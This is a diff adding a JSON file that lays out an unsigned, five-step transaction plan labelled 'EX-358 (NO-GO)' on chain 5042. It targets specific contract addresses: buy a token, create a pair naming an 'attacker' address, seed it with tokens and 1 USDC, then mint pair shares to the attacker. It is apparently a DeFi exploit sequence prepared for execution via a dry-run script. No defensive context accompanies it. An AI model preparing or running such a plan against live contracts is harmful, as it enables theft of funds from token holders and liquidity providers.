@@ -1,0 +1,13 @@
+{
+  "chain_id": 5042,
+  "note": "Unsigned transaction-plan template for EX-358 (NO-GO). Dynamic token/pair amounts must be recomputed after each mined tx. Dry-run output from arc_execute.py is authoritative; no private key is included.",
+  "from": "0x000000000000000000000000000000000000bEEF",
+  "stage": "preseed",
+  "transactions": [
+    {"step": 1, "to": "0x73115DF7a31142A4058AdA1BF2CD9c3f9B177dd2", "value_wei": "1000000000000000000", "data": "0xa1775ea5", "function": "buy(uint256)", "args": ["0"]},
+    {"step": 2, "to": "0x32330C2400a6e0830D56661169eBB6C147E3577a", "value_wei": "0", "data": "0x76f79738 + abi.encode(token,USDC,attacker)", "function": "createPair(address,address,address)"},
+    {"step": 3, "to": "TOKEN", "value_wei": "0", "data": "abi.encodeWithSelector(IERC20.transfer, pair, boughtTokenBalance)", "function": "token.transfer(pair,amount)"},
+    {"step": 4, "to": "0x3600000000000000000000000000000000000000", "value_wei": "0", "data": "abi.encodeWithSelector(IERC20.transfer, pair, 1)", "function": "USDC.transfer(pair,1)"},
+    {"step": 5, "to": "PAIR", "value_wei": "0", "data": "abi.encodeWithSelector(IPair.mint, attacker)", "function": "pair.mint(attacker)"}
+  ]
+}
